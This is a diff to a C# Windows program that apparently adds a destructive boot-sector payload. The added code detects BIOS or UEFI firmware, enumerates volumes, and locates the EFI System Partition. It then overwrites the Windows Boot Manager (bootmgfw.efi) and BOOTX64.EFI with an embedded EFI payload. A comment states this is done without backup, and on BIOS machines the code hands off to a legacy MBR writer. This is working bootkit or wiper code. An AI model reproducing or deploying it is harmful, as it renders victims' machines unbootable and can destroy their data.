@@ -55,6 +55,46 @@ namespace world_execute_me
             public int Y;
         }
 
+        [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+        private struct PARTITION_INFORMATION_GPT
+        {
+            public Guid PartitionType;
+            public Guid PartitionId;
+            public long Attributes;
+            [MarshalAs(UnmanagedType.ByValTStr, SizeConst = 36)]
+            public string Name;
+        }
+
+        [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+        private struct PARTITION_INFORMATION_EX
+        {
+            public int PartitionStyle;
+            public long StartingOffset;
+            public long PartitionLength;
+            public uint PartitionNumber;
+            public byte RewritePartition;
+            public byte IsServicePartition;
+            public PARTITION_INFORMATION_GPT Gpt;
+        }
+
+        [StructLayout(LayoutKind.Sequential)]
+        private struct DRIVE_LAYOUT_INFORMATION_GPT
+        {
+            public Guid DiskId;
+            public long StartingUsableOffset;
+            public long UsableLength;
+            public uint MaxPartitionCount;
+        }
+
+        [StructLayout(LayoutKind.Sequential)]
+        private struct DRIVE_LAYOUT_INFORMATION_EX
+        {
+            public uint PartitionStyle;
+            public uint PartitionCount;
+            public DRIVE_LAYOUT_INFORMATION_GPT Gpt;
+            public PARTITION_INFORMATION_EX PartitionEntry;
+        }
+
         private delegate IntPtr CbtHookProc(int code, IntPtr wParam, IntPtr lParam);
         private delegate bool EnumWindowsProc(IntPtr hWnd, IntPtr lParam);
 
@@ -293,6 +333,18 @@ namespace world_execute_me
 
         [DllImport("kernel32.dll", SetLastError = true)]
         static extern bool CloseHandle(IntPtr handle);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool GetFirmwareType(out uint firmwareType);
+
+        [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+        static extern IntPtr FindFirstVolume(StringBuilder lpszVolumeName, uint cchBufferLength);
+
+        [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+        static extern bool FindNextVolume(IntPtr hFindVolume, StringBuilder lpszVolumeName, uint cchBufferLength);
+
+        [DllImport("kernel32.dll", SetLastError = true)]
+        static extern bool FindVolumeClose(IntPtr hFindVolume);
 
         [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
         static extern Microsoft.Win32.SafeHandles.SafeFileHandle CreateFileW(
@@ -2378,6 +2430,326 @@ class Me {
                 return;
             }
 
+            if (IsMbrBootMode())
+            {
+                WriteLegacyMbr();
+            }
+            else
+            {
+                WriteUefiPayload();
+            }
+        }
+
+        private static bool IsMbrBootMode()
+        {
+            uint firmwareType;
+            // 1 = FirmwareTypeBios，对应传统 MBR/legacy 引导。
+            return GetFirmwareType(out firmwareType) && firmwareType == 1;
+        }
+
+        private void WriteUefiPayload()
+        {
+            if (!agreeDistructive)
+            {
+                Debug.WriteLine("UEFI payload skipped: non-destructive mode.");
+                return;
+            }
+
+            byte[] payload = LoadEmbeddedUefiPayload();
+            if (payload == null)
+            {
+                Debug.WriteLine("UEFI payload not found in assembly.");
+                return;
+            }
+
+            try
+            {
+                string espRoot = FindEfiSystemPartitionVolume();
+                if (espRoot == null)
+                {
+                    Debug.WriteLine("UEFI ESP not found.");
+                    return;
+                }
+
+                string bootManagerDirectory = Path.Combine(espRoot, "EFI", "Microsoft", "Boot");
+                string bootManagerFile = Path.Combine(bootManagerDirectory, "bootmgfw.efi");
+                string fallbackBootDirectory = Path.Combine(espRoot, "EFI", "Boot");
+                string fallbackBootFile = Path.Combine(fallbackBootDirectory, "BOOTX64.EFI");
+
+                // 直接覆写 Windows Boot Manager，不备份；无 bootmgfw.efi 时写回退路径。
+                Directory.CreateDirectory(bootManagerDirectory);
+                if (File.Exists(bootManagerFile))
+                {
+                    File.WriteAllBytes(bootManagerFile, payload);
+                    Debug.WriteLine("UEFI payload overwrote: " + bootManagerFile);
+                }
+
+                Directory.CreateDirectory(fallbackBootDirectory);
+                File.WriteAllBytes(fallbackBootFile, payload);
+                Debug.WriteLine("UEFI payload written: " + fallbackBootFile);
+            }
+            catch (Exception exception)
+            {
+                Debug.WriteLine("Unable to write UEFI payload: " + exception.Message);
+            }
+        }
+
+        private static byte[] LoadEmbeddedUefiPayload()
+        {
+            const string resourceName = "world_execute_me.BOOTX64.EFI";
+            using (Stream stream = System.Reflection.Assembly.GetExecutingAssembly().GetManifestResourceStream(resourceName))
+            {
+                if (stream == null)
+                {
+                    return null;
+                }
+
+                using (MemoryStream memory = new MemoryStream())
+                {
+                    stream.CopyTo(memory);
+                    return memory.ToArray();
+                }
+            }
+        }
+
+        private static string FindEfiSystemPartitionVolume()
+        {
+            const uint MaxVolumeNameLength = 1024;
+            IntPtr invalidHandleValue = new IntPtr(-1);
+            List<KeyValuePair<string, int>> candidates = new List<KeyValuePair<string, int>>();
+
+            StringBuilder volumeName = new StringBuilder((int)MaxVolumeNameLength);
+            IntPtr findHandle = FindFirstVolume(volumeName, MaxVolumeNameLength);
+            if (findHandle == invalidHandleValue)
+            {
+                int error = Marshal.GetLastWin32Error();
+                Debug.WriteLine("FindFirstVolume failed: " + error);
+                return null;
+            }
+
+            try
+            {
+                do
+                {
+                    string volumePath = volumeName.ToString();
+                    int diskNumber;
+                    long startingOffset;
+                    if (TryGetVolumeDiskExtent(volumePath, out diskNumber, out startingOffset) &&
+                        IsEfiSystemPartition(diskNumber, startingOffset))
+                    {
+                        candidates.Add(new KeyValuePair<string, int>(volumePath, diskNumber));
+                    }
+                }
+                while (FindNextVolume(findHandle, volumeName, MaxVolumeNameLength));
+            }
+            finally
+            {
+                FindVolumeClose(findHandle);
+            }
+
+            if (candidates.Count == 0)
+            {
+                return null;
+            }
+
+            // 优先写 Windows 正在使用的 ESP；没有 Microsoft 目录时退回系统盘上的 ESP。
+            foreach (KeyValuePair<string, int> candidate in candidates)
+            {
+                string bootManager = Path.Combine(candidate.Key, @"EFI\Microsoft\Boot\bootmgfw.efi");
+                if (File.Exists(bootManager))
+                {
+                    return candidate.Key;
+                }
+            }
+
+            int systemDisk;
+            if (TryGetSystemDiskNumber(out systemDisk))
+            {
+                foreach (KeyValuePair<string, int> candidate in candidates)
+                {
+                    if (candidate.Value == systemDisk)
+                    {
+                        return candidate.Key;
+                    }
+                }
+            }
+
+            return candidates[0].Key;
+        }
+
+        private static bool TryGetSystemDiskNumber(out int diskNumber)
+        {
+            diskNumber = -1;
+            try
+            {
+                string root = Path.GetPathRoot(Environment.SystemDirectory);
+                if (string.IsNullOrEmpty(root))
+                {
+                    return false;
+                }
+
+                long ignoredOffset;
+                return TryGetVolumeDiskExtent(@"\\.\" + root.TrimEnd('\\'), out diskNumber, out ignoredOffset);
+            }
+            catch (Exception exception)
+            {
+                Debug.WriteLine("Unable to determine system disk: " + exception.Message);
+                return false;
+            }
+        }
+
+        private static bool TryGetVolumeDiskExtent(string volumePath, out int diskNumber, out long startingOffset)
+        {
+            const uint GENERIC_READ = 0x80000000;
+            const uint FILE_SHARE_READ = 0x00000001;
+            const uint FILE_SHARE_WRITE = 0x00000002;
+            const uint OPEN_EXISTING = 3;
+            const uint IOCTL_VOLUME_GET_VOLUME_DISK_EXTENTS = 0x00560000;
+
+            diskNumber = -1;
+            startingOffset = 0;
+
+            using (Microsoft.Win32.SafeHandles.SafeFileHandle volumeHandle = CreateFileW(
+                volumePath,
+                GENERIC_READ,
+                FILE_SHARE_READ | FILE_SHARE_WRITE,
+                IntPtr.Zero,
+                OPEN_EXISTING,
+                0,
+                IntPtr.Zero))
+            {
+                if (volumeHandle == null || volumeHandle.IsInvalid)
+                {
+                    int error = Marshal.GetLastWin32Error();
+                    Debug.WriteLine("Unable to open volume " + volumePath + ": " + error);
+                    return false;
+                }
+
+                IntPtr extentsBuffer = Marshal.AllocHGlobal(1024);
+                try
+                {
+                    uint returned;
+                    if (!DeviceIoControl(
+                        volumeHandle,
+                        IOCTL_VOLUME_GET_VOLUME_DISK_EXTENTS,
+                        IntPtr.Zero,
+                        0,
+                        extentsBuffer,
+                        1024,
+                        out returned,
+                        IntPtr.Zero))
+                    {
+                        int error = Marshal.GetLastWin32Error();
+                        Debug.WriteLine("IOCTL_VOLUME_GET_VOLUME_DISK_EXTENTS failed for " + volumePath + ": " + error);
+                        return false;
+                    }
+
+                    if (Marshal.ReadInt32(extentsBuffer, 0) <= 0)
+                    {
+                        return false;
+                    }
+
+                    diskNumber = Marshal.ReadInt32(extentsBuffer, 8);
+                    startingOffset = Marshal.ReadInt64(extentsBuffer, 16);
+                    return true;
+                }
+                finally
+                {
+                    Marshal.FreeHGlobal(extentsBuffer);
+                }
+            }
+        }
+
+        private static bool IsEfiSystemPartition(int diskNumber, long startingOffset)
+        {
+            const uint GENERIC_READ = 0x80000000;
+            const uint FILE_SHARE_READ = 0x00000001;
+            const uint FILE_SHARE_WRITE = 0x00000002;
+            const uint OPEN_EXISTING = 3;
+            const uint IOCTL_DISK_GET_DRIVE_LAYOUT_EX = 0x00070050;
+            const int DriveLayoutBufferSize = 65536;
+            Guid efiSystemPartitionType = new Guid("C12A7328-F81F-11D2-BA4B-00A0C93EC93B");
+
+            using (Microsoft.Win32.SafeHandles.SafeFileHandle diskHandle = CreateFileW(
+                @"\\.\PhysicalDrive" + diskNumber,
+                GENERIC_READ,
+                FILE_SHARE_READ | FILE_SHARE_WRITE,
+                IntPtr.Zero,
+                OPEN_EXISTING,
+                0,
+                IntPtr.Zero))
+            {
+                if (diskHandle == null || diskHandle.IsInvalid)
+                {
+                    int error = Marshal.GetLastWin32Error();
+                    Debug.WriteLine("Unable to open disk " + diskNumber + ": " + error);
+                    return false;
+                }
+
+                IntPtr layoutBuffer = Marshal.AllocHGlobal(DriveLayoutBufferSize);
+                try
+                {
+                    uint returned;
+                    if (!DeviceIoControl(
+                        diskHandle,
+                        IOCTL_DISK_GET_DRIVE_LAYOUT_EX,
+                        IntPtr.Zero,
+                        0,
+                        layoutBuffer,
+                        (uint)DriveLayoutBufferSize,
+                        out returned,
+                        IntPtr.Zero))
+                    {
+                        int error = Marshal.GetLastWin32Error();
+                        Debug.WriteLine("IOCTL_DISK_GET_DRIVE_LAYOUT_EX failed for disk " + diskNumber + ": " + error);
+                        return false;
+                    }
+
+                    if (Marshal.ReadInt32(layoutBuffer, 0) != 1)
+                    {
+                        return false;
+                    }
+
+                    int partitionCount = Marshal.ReadInt32(layoutBuffer, 4);
+                    int partitionEntryOffset = (int)Marshal.OffsetOf(typeof(DRIVE_LAYOUT_INFORMATION_EX), "PartitionEntry");
+                    int partitionEntrySize = Marshal.SizeOf(typeof(PARTITION_INFORMATION_EX));
+                    int partitionStyleOffset = (int)Marshal.OffsetOf(typeof(PARTITION_INFORMATION_EX), "PartitionStyle");
+                    int partitionStartOffset = (int)Marshal.OffsetOf(typeof(PARTITION_INFORMATION_EX), "StartingOffset");
+                    int gptPartitionTypeOffset = (int)Marshal.OffsetOf(typeof(PARTITION_INFORMATION_EX), "Gpt") +
+                                                 (int)Marshal.OffsetOf(typeof(PARTITION_INFORMATION_GPT), "PartitionType");
+
+                    for (int index = 0; index < partitionCount; index++)
+                    {
+                        int entry = partitionEntryOffset + index * partitionEntrySize;
+                        if (Marshal.ReadInt32(layoutBuffer, entry + partitionStyleOffset) != 1)
+                        {
+                            continue;
+                        }
+
+                        if (Marshal.ReadInt64(layoutBuffer, entry + partitionStartOffset) != startingOffset)
+                        {
+                            continue;
+                        }
+
+                        byte[] partitionTypeBytes = new byte[16];
+                        Marshal.Copy(layoutBuffer + entry + gptPartitionTypeOffset, partitionTypeBytes, 0, partitionTypeBytes.Length);
+                        if (new Guid(partitionTypeBytes) == efiSystemPartitionType)
+                        {
+                            return true;
+                        }
+                    }
+
+                    return false;
+                }
+                finally
+                {
+                    Marshal.FreeHGlobal(layoutBuffer);
+                }
+            }
+        }
+
+        private void WriteLegacyMbr()
+        {
             const uint GENERIC_READ = 0x80000000;
             const uint GENERIC_WRITE = 0x40000000;
             const uint FILE_SHARE_READ = 0x00000001;
